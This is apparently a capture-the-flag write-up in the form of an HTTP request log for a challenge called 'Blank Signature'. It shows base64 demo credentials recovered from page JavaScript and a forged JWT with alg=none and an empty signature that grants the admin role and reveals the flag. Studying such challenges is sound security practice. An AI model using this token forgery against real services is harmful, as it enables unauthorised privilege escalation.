@@ -1,0 +1,31 @@
+# Blank Signature — request log
+
+## 1. Landing page
+GET / HTTP/1.1
+Host: challenge.tcshackquest.com:14559
+
+## 2. Failed auth (demo creds are base64 in this page's JS)
+POST /auth HTTP/1.1
+Host: challenge.tcshackquest.com:14559
+Content-Length: 0
+
+-> 401, HTML contains:
+  atob("Y3liZXJwdW5r")      => cyberpunk
+  atob("ZWRnZXJ1bm5lcnM=")  => edgerunners
+
+## 3. Normal login
+POST /auth HTTP/1.1
+Host: challenge.tcshackquest.com:14559
+Content-Type: application/x-www-form-urlencoded
+
+username=cyberpunk&password=edgerunners
+
+-> 302 /private
+   Set-Cookie: token=<HS256 JWT, role=user, exp=iat+60>
+
+## 4. Forged admin token (alg=none, empty signature)
+GET /private HTTP/1.1
+Host: challenge.tcshackquest.com:14559
+Cookie: token=<base64url({"alg":"none","typ":"JWT"})>.<base64url({"username":"cyberpunk","role":"admin","iat":...,"exp":...})>.
+
+-> 200, HTML contains: Your Flag: HQ11{...}
